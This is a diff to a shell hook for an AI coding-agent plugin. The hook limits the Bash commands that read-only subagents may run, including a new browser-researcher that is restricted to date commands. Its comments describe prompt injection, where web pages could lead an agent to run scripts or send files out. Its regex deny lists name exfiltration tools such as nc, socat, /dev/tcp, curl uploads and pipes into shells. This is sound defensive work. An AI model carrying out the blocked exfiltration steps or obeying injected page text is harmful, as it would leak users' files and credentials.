@@ -3,7 +3,8 @@
 #
 # Blocks Bash commands that modify files, git state, or installed software when
 # they come from one of crew-chief's read-only agents (scanner, deep-reader,
-# reviewer, security-reviewer, verifier, researcher, critic, planner, ui-smoke, ui-designer, ui-scout). Reading, listing, and running tests stay allowed.
+# reviewer, security-reviewer, verifier, researcher, browser-researcher, critic, planner, ui-smoke, ui-designer, ui-scout). Reading, listing, and running tests stay allowed.
+# (browser-researcher's browser calls are limited by scripts/browser-guard.sh; here it is a read-only agent like researcher.)
 #
 # File tools: the only write a read-only agent may make is a Write into the crew-chief
 # reports folder, ${TMPDIR:-/tmp}/crew-chief-reports (a long report goes there, a short
@@ -54,12 +55,12 @@ case "$1" in
   --always) ;;
   --project)
     case "$(field agent_type)" in
-      scanner|deep-reader|reviewer|security-reviewer|verifier|researcher|critic|ui-smoke|planner|ui-designer|ui-scout) ;;
+      scanner|deep-reader|reviewer|security-reviewer|verifier|researcher|browser-researcher|critic|ui-smoke|planner|ui-designer|ui-scout) ;;
       *) exit 0 ;;
     esac ;;
   *)
     case "$(field agent_type)" in
-      crew-chief:scanner|crew-chief:deep-reader|crew-chief:reviewer|crew-chief:security-reviewer|crew-chief:verifier|crew-chief:researcher|crew-chief:critic|crew-chief:ui-smoke|crew-chief:planner|crew-chief:ui-designer|crew-chief:ui-scout) ;;
+      crew-chief:scanner|crew-chief:deep-reader|crew-chief:reviewer|crew-chief:security-reviewer|crew-chief:verifier|crew-chief:researcher|crew-chief:browser-researcher|crew-chief:critic|crew-chief:ui-smoke|crew-chief:planner|crew-chief:ui-designer|crew-chief:ui-scout) ;;
       *) exit 0 ;;
     esac ;;
 esac
@@ -294,6 +295,159 @@ block() {
   exit 2
 }
 
+# browser-researcher reads pages that may carry instructions while its browser holds the user's logins, so its Bash is
+# limited to three exact commands: today's date, the date with the time, and the temp folder path (plus the progress
+# line above). Everything else (curl, cat, pbpaste, open, ...) is denied. The researcher keeps the general rules below.
+if [ "$agent" = "browser-researcher" ]; then
+  bcmd=$(printf '%s' "$cmd" | sed -e 's/^[[:space:]]*//' -e 's/[[:space:]]*$//')
+  case "$bcmd" in
+    'date +%F'|"date '+%Y-%m-%d %H:%M'"|'date "+%Y-%m-%d %H:%M"'|'date +%Y-%m-%d'|'printf %s "${TMPDIR:-/tmp}"') exit 0 ;;
+  esac
+  echo 'Blocked by crew-chief: browser-researcher may run only these Bash commands: date +%F, date "+%Y-%m-%d %H:%M", printf %s "${TMPDIR:-/tmp}" and the crew-progress line. Write files with the Write tool.' >&2
+  exit 2
+fi
+
+# Every read-only agent: no starting other programs or the browser through the OS (open, osascript, automator,
+# shortcuts run), no browser-preflight.sh (only the main session may run it), no shell that reads its script from
+# stdin, a pipe or `-c "$(...)"`, no env -S, no find -exec of a shell, and no running a file that sits in the
+# crew-chief reports folder or the system temp folder (a page could get an agent to Write a script there and run it).
+# A script inside the project (its cwd or git root, even when the project itself lives under the temp folder) and the
+# project's own test commands still run. This is a denylist: it makes the usual tricks fail, it is not a sandbox.
+# Every name check runs twice: on the command, and on a copy with all quotes and backslashes removed (c""url, o''pen,
+# c\url and "open" are the same command to the shell).
+q="[\"']"
+# A command name: at the start, after ; & | or a backtick, after a ( that opens a subshell or $(, or inside sh -c '...';
+# after wrappers (rtk proxy, arch, env, nice, xargs, timeout, ...) with their flags; with or without a path.
+pos='(^|[;&|`]|(^|[;&|$])[[:space:]]*[(]|(sh|bash|zsh|dash|ksh)[[:space:]]+-[a-z]*c[[:space:]]+["'"'"']?)[[:space:]]*'
+wrap='((rtk([[:space:]]+proxy)?|proxy|arch|env|nice|nohup|exec|command|builtin|time|timeout|xargs|sudo|doas|stdbuf|caffeinate)([[:space:]]+(-[^[:space:]]*|[A-Za-z_][A-Za-z0-9_]*=[^[:space:]]*|[0-9]+[smhd]?|[{][}]))*[[:space:]]+)*'
+dir='([^[:space:];&|]*/)?'
+shells='(sh|bash|zsh|dash|ksh)'
+interp='(sh|bash|zsh|dash|ksh|source|\.|python[0-9.]*|pypy[0-9.]*|node|nodejs|perl|ruby|php|deno|bun|osascript)'
+dq=$(printf '%s' "$cmd" | tr -d "\"'\\\\")
+
+# resolve_path <path>: the physical path (.., symlinks and /tmp vs /private/tmp resolved through the nearest existing
+# folder); GLOB, VAR or DOTS when it cannot be checked.
+resolve_path() {
+  _p=$1
+  case "$_p" in *'?'*|*'*'*|*'['*) echo GLOB; return ;; esac
+  _tp=$(printf '%s' "${TMPDIR:-/tmp}" | tr -s '/')
+  _tp=${_tp%/}
+  _p=$(printf '%s' "$_p" | sed -E 's#^\$\{TMPDIR(:-[^}]*)?\}#'"$_tp"'#; s#^\$TMPDIR#'"$_tp"'#')
+  case "$_p" in '~'|'~/'*) _p="$HOME${_p#\~}" ;; esac
+  case "$_p" in *'$'*|*'~'*) echo VAR; return ;; esac
+  case "$_p" in /*) ;; *) _b=$(field cwd); [ -n "$_b" ] || _b=${CLAUDE_PROJECT_DIR:-$PWD}; _p="$_b/$_p" ;; esac
+  _d=$(dirname "$_p")
+  _n=$(basename "$_p")
+  _rest=
+  while [ ! -d "$_d" ] && [ "$_d" != / ]; do
+    _rest="/$(basename "$_d")$_rest"
+    _d=$(dirname "$_d")
+  done
+  case "$_rest" in */..|*/../*) echo DOTS; return ;; esac
+  _r=$(cd "$_d" 2>/dev/null && pwd -P) || { echo DOTS; return; }
+  printf '%s' "$_r$_rest/$_n" | tr -s '/'
+}
+
+# tmp_place <path>: prints reports, temp, GLOB, VAR or DOTS when running that path must be denied; nothing otherwise.
+tmp_place() {
+  _p=$(resolve_path "$1")
+  case "$_p" in GLOB|VAR|DOTS) echo "$_p"; return ;; esac
+  case "$_p" in */crew-chief-reports|*/crew-chief-reports/*) echo reports; return ;; esac
+  _tmp=$(printf '%s' "${TMPDIR:-/tmp}" | tr -s '/')
+  _tmp=${_tmp%/}
+  _tmpp=$(cd "$_tmp" 2>/dev/null && pwd -P)
+  case "$_p" in "$_tmp"/*|"${_tmpp:-/nonexistent}"/*|/tmp/*|/private/tmp/*|/var/folders/*|/private/var/folders/*) ;; *) return ;; esac
+  # This plugin's own files (a plugin loaded from a folder under the temp folder) are not something an agent wrote.
+  _own=$(cd "$(dirname "$0")/.." 2>/dev/null && pwd -P)
+  case "$_p" in "$_own"/*) return ;; esac
+  _proj=$(field cwd)
+  [ -n "$_proj" ] || _proj=${CLAUDE_PROJECT_DIR:-$PWD}
+  _top=$(git -C "$_proj" rev-parse --show-toplevel 2>/dev/null) || _top=
+  for _r in "$(cd "$_proj" 2>/dev/null && pwd -P)" "$( [ -n "$_top" ] && cd "$_top" 2>/dev/null && pwd -P)"; do
+    _r=${_r%/}
+    [ -n "$_r" ] || continue
+    case "$_p" in "$_r"/*) return ;; esac
+  done
+  echo temp
+}
+
+ro_checks() {
+  s=$1
+  printf '%s' "$s" | grep -qE "${pos}${wrap}${dir}(open|xdg-open|osascript|automator|shortcuts[[:space:]]+run)([[:space:]]|\$)" && block "starting programs through the system (open, osascript, automator, shortcuts)"
+  case "$s" in
+    *browser-preflight*)
+      if ! { printf '%s' "$s" | grep -qE '^[[:space:]]*(grep|egrep|rg|cat|head|tail|ls|wc|file|stat)([[:space:]]|$)' \
+        && ! printf '%s' "$s" | grep -qE -e '[;&|<>`()]' -e '--pre' && [ "$(printf '%s' "$s" | wc -l)" -eq 0 ]; }; then
+        block "browser-preflight.sh is for the main session only"
+      fi ;;
+  esac
+  printf '%s' "$s" | grep -qE '(^|[^[:alnum:]_-])env([[:space:]]+-[^[:space:]]*)*[[:space:]]+(-[a-zA-Z]*S|--split-string)' && block "env -S (it runs a command line it builds itself)"
+  printf '%s' "$s" | grep -qE "(^|[^[:alnum:]_-])find[[:space:]][^;&|]*-(exec|execdir|ok|okdir)[[:space:]]+${wrap}${dir}${interp}([[:space:]]|\$)" && block "find -exec of a shell or an interpreter"
+  # A shell that reads its script from stdin or a pipe, or from -c "$(...)".
+  printf '%s' "$s" | grep -qE "[|][[:space:]]*${wrap}${dir}${shells}([[:space:]]|\$)" && block "a script piped into a shell"
+  printf '%s' "$s" | grep -qE "${pos}${wrap}${dir}${shells}([[:space:]]+-[^[:space:]]*)*[[:space:]]*(<|\$|[;&|)])" && block "a shell reading its script from stdin"
+  printf '%s' "$s" | grep -qE "${pos}${wrap}${dir}${shells}([[:space:]]+-[^[:space:]]*)*[[:space:]]+-[a-z]*s([[:space:]]|\$)" && block "a shell reading its script from stdin"
+  printf '%s' "$s" | grep -qE "${shells}[[:space:]]+-[a-z]*c[[:space:]]+${q}?[^\"']*(\\\$\\(|\`)" && block "a shell running a command line built by a substitution"
+  # Running a file: what follows an interpreter, or a path in command position (/x, ~/x, \$X, ./x, ../x).
+  set -f
+  for t in $(printf '%s' "$s" | grep -oE "${pos}${wrap}(${interp}([[:space:]]+-[^[:space:]]*)*[[:space:]]+)?${q}?(/|~|\\\$|\\.\\.?/)[^[:space:]\"';&|)]*" | sed -E "s/^.*[[:space:]\"';&|(\`]//"); do
+    case "$(tmp_place "$t")" in
+      reports|temp) set +f; block "running a file from the reports or temp folder" ;;
+      GLOB|VAR|DOTS) set +f; block "running a path the guard cannot check (a glob, a variable or ..)" ;;
+    esac
+  done
+  # cd or pushd into such a folder, then run something there.
+  for d in $(printf '%s' "$s" | grep -oE "${pos}${wrap}(cd|pushd)[[:space:]]+${q}?[^[:space:]\"';&|)]+" | sed -E "s/^.*(cd|pushd)[[:space:]]+[\"']?//"); do
+    case "$(tmp_place "$d/x")" in
+      '') ;;
+      *) printf '%s' "$s" | grep -qE "[;&|][[:space:]]*${wrap}(\\./|${interp}[[:space:]])" && { set +f; block "running a file from the reports or temp folder"; } ;;
+    esac
+  done
+  set +f
+}
+ro_checks "$cmd"
+ro_checks "$dq"
+
+# researcher reads untrusted pages and may also read local files, so a page could ask it to send a file out. Its curl
+# stays a reader (curl -sL <url> | grep, | pdftotext - - | grep): request bodies, uploads, non-GET methods, headers or
+# queries read from a file, shell values and substitutions, input piped or redirected into curl or wget, wget's post
+# options, interpreter one-liners, and the network tools (nc, ssh, scp, rsync, openssl s_client, npx, ...) are denied.
+# Not closed here: WebFetch and a plain GET can still carry text it typed into a URL (see docs/guide/hooks.md).
+researcher_checks() {
+  s=$1
+  printf '%s' "$s" | grep -qE "${pos}${wrap}${dir}(nc|ncat|netcat|socat|telnet|ssh|scp|sftp|rsync|ftp|tftp|lftp|npx|bunx|pnpx|uvx|tclsh|wish|expect|xargs)([[:space:]]|\$)" && block "network tool or command runner (it could send a file out)"
+  printf '%s' "$s" | grep -qE "(^|[^[:alnum:]_-])(openssl[[:space:]]+s_client|deno[[:space:]]+run)([[:space:]]|\$)" && block "network tool (it could send a file out)"
+  printf '%s' "$s" | grep -qE '(^|[^[:alnum:]_-])git[[:space:]]+([^;&|]*[[:space:]])?-c[[:space:]]*http\.' && block "git with http settings"
+  printf '%s' "$s" | grep -qE '/dev/(tcp|udp)/' && block "network socket (it could send a file out)"
+  printf '%s' "$s" | grep -qE '/inet6?/(tcp|udp)/' && block "awk network special file"
+  if printf '%s' "$s" | grep -qE '(^|[^[:alnum:]_-])(curl|wget)([[:space:]]|$)'; then
+    printf '%s' "$s" | grep -qE '(^|[^<])<([^<(]|$)' && block "input redirected into a command with curl or wget"
+  fi
+  printf '%s' "$s" | grep -qE "[|][[:space:]]*((sh|bash|zsh|dash|ksh)[[:space:]]+-[a-z]*c[[:space:]]+${q}?)?${wrap}${dir}(curl|wget)([[:space:]]|\$)" && block "input piped into curl or wget"
+  printf '%s' "$s" | grep -qE "curl[^|;&]*[[:space:]]-[a-zA-Z]*[dFT]" && block "curl that sends data (a body, a form, an upload or a file)"
+  printf '%s' "$s" | grep -qE "curl[^|;&]*[[:space:]](--data|--data-[a-z]+|--json|--form|--form-string|--upload-file|--url-query|--variable|--expand-[a-z]+)([[:space:]=@\"']|\$)" && block "curl that sends data (a body, a form, an upload or a file)"
+  printf '%s' "$s" | grep -qE "curl[^|;&]*[[:space:]](-[a-zA-Z]*H[[:space:]]*|--(proxy-)?header[[:space:]=]*)${q}?@" && block "curl headers read from a file"
+  meth="curl[^|;&]*[[:space:]](-[a-zA-Z]*X[[:space:]]*|--request[[:space:]=]+)${q}?"
+  printf '%s' "$s" | grep -qE "${meth}[A-Za-z]" && ! printf '%s' "$s" | grep -qE "${meth}(GET|HEAD)${q}?([[:space:]]|\$)" && block "curl with a method other than GET or HEAD"
+  printf '%s' "$s" | grep -qE "wget[^|;&]*[[:space:]](--post-data|--post-file|--body-data|--body-file|--method|--header|-i|--input-file)([[:space:]=]|\$)" && block "wget that sends data or reads a file"
+  # Interpreter one-liners and code from stdin can reach the network with whatever they read; researcher has no use for
+  # them. python3 -m json.tool (pretty-printing JSON) is the one form kept.
+  si=$(printf '%s' "$s" | sed -E 's/python[0-9.]*[[:space:]]+-m[[:space:]]+json\.tool/jsontool/g')
+  printf '%s' "$si" | grep -qE "${pos}${wrap}${dir}${interp}([[:space:]]+[^[:space:];&|]*)*[[:space:]]+(-[a-zA-Z]*[ceEpr]|--eval|--print|--command|eval|-)([[:space:]=]|\$)" && block "an interpreter one-liner or code from stdin"
+  printf '%s' "$si" | grep -qE "[|][[:space:]]*${wrap}${dir}${interp}([[:space:]]|\$)" && block "code piped into an interpreter"
+  printf '%s' "$si" | grep -qE "${pos}${wrap}${dir}${interp}([[:space:]]+[^[:space:];&|]*)*[[:space:]]*<<?" && block "code from stdin into an interpreter"
+}
+if [ "$agent" = "researcher" ]; then
+  # Substitution anywhere (git ls-remote "https://x/$(cat f)", dig $(base64 < f).x): only $(date) with a plain +format
+  # is harmless (the documented report-name form). Checked on the command as written.
+  nodate=$(printf '%s' "$cmd" | sed -E 's/\$\(date([[:space:]]+(\+[%A-Za-z0-9_:.,-]*|"\+[%A-Za-z0-9_:., -]*"|'"'"'\+[%A-Za-z0-9_:., -]*'"'"'))?[[:space:]]*\)//g')
+  printf '%s' "$nodate" | grep -qE '\$\(|`|<\(' && block "command substitution (only \$(date +FORMAT) is allowed)"
+  printf '%s' "$cmd" | grep -qE "(curl|wget)[^|;&]*(\\$|\`|<\()" && block "a shell value or substitution in a curl or wget command (it could carry a file or a secret out)"
+  printf '%s' "$nodate" | grep -qE "${pos}${wrap}\\\$" && block "a command named by a variable"
+  researcher_checks "$cmd"
+  researcher_checks "$dq"
+fi
+
 # ui-scout may run one narrow headless Chrome command (see scout_chrome); anything else goes through the checks below.
 if [ "$agent" = "ui-scout" ]; then
   scout_bin=
@@ -325,7 +479,17 @@ if [ "$agent" = "critic" ]; then
   done
 fi
 # The screenshot script writes files: only ui-scout, only its exact form above.
-printf '%s' "$cmd" | grep -q 'ui-shot\.mjs' && block "the screenshot script is only for ui-scout, in its one exact form"
+# Default deny: any command that mentions it is blocked, unless the whole command is one plain reader (grep, cat,
+# node --check ...) with no pipe, list, substitution, redirect or newline, so it cannot run the script behind a wrapper.
+case "$cmd" in
+  *ui-shot.mjs*)
+    shot_plain=0
+    if printf '%s' "$cmd" | grep -qE '^[[:space:]]*(rtk[[:space:]]+)?(grep|egrep|rg|cat|head|tail|ls|wc|file|stat|node[[:space:]]+(--check|-c))([[:space:]]|$)' \
+      && ! printf '%s' "$cmd" | grep -qE -e '[;&|<>`()]' -e '--pre' \
+      && [ "$(printf '%s' "$cmd" | wc -l)" -eq 0 ]; then shot_plain=1; fi
+    [ "$shot_plain" -eq 1 ] || block "the screenshot script is only for ui-scout, in its one exact form"
+    ;;
+esac
 
 # Drop harmless redirections (to /dev/null, fd duplication) before looking for writes.
 stripped=$(printf '%s' "$cmd" | sed -E 's#[0-9&]?>>?[[:space:]]*/dev/null##g; s#[0-9]?>&[0-9]##g')
@@ -333,7 +497,14 @@ stripped=$(printf '%s' "$cmd" | sed -E 's#[0-9&]?>>?[[:space:]]*/dev/null##g; s#
 writers='rm|rmdir|mv|cp|chmod|chown|ln|truncate|dd|tee|touch|mkdir|kill|pkill|killall'
 installers='brew|apt|apt-get|yum|pip|pip3|npm|pnpm|yarn|bun|cargo|gem'
 printf '%s' "$cmd" | grep -qE "(^|[;&|(\`[:space:]])($writers|$installers)([[:space:]]|\$)" && block "file or package change"
-printf '%s' "$cmd" | grep -qE 'go[[:space:]]+(get|install|mod)|curl[^|]*[[:space:]]-[a-zA-Z]*[oO]' && block "download or install"
+printf '%s' "$cmd" | grep -qE 'go[[:space:]]+(get|install|mod)|curl[^|]*[[:space:]]-[a-zA-Z]*[oODcK]|curl[^|]*[[:space:]]--(output|output-dir|remote-name|remote-name-all|dump-header|cookie-jar|trace|trace-ascii|stderr|hsts|alt-svc|libcurl|config)([[:space:]=]|$)' && block "download or install"
+# pdftotext writes a file unless its output argument is - (stdout): curl -sL <url> | pdftotext - - | grep ... is the
+# read form (stderr to /dev/null or 2>&1 is fine: checked on the command without those); pdftotext a.pdf (writes a.txt)
+# and pdftotext - out.txt are writes.
+# Any mention of pdftotext (after env, nice, xargs, sh -c, a path ...) must be the read form; an option that takes a value
+# (-opw, -upw, -enc, -eol, -cfg) could swallow the final - and leave a file name as the output, so those are writes too.
+printf '%s' "$stripped" | grep -oE '(^|[^[:alnum:]_-])pdftotext([[:space:]][^|;&]*)?' | grep -vqE '[[:space:]]-[[:space:]]*$' && block "pdftotext into a file (use - as its output)"
+printf '%s' "$stripped" | grep -qE '(^|[^[:alnum:]_-])pdftotext[^|;&]*[[:space:]]-(opw|upw|enc|eol|cfg|xpdf)([[:space:]]|$)' && block "pdftotext option that takes a value (could name a file)"
 printf '%s' "$cmd" | grep -qE 'git[[:space:]]+([^|;&]*[[:space:]])?(commit|push|checkout|switch|branch|reset|rebase|merge|stash|add|rm|mv|tag|clean|restore|apply|cherry-pick|pull|fetch|init|clone)([[:space:]]|$)' && block "git write"
 printf '%s' "$cmd" | grep -qE 'sed[[:space:]]+(-[a-zA-Z]*i|--in-place)|perl[[:space:]]+-[a-zA-Z]*i' && block "in-place edit"
 printf '%s' "$stripped" | grep -q '>' && block "output redirection"
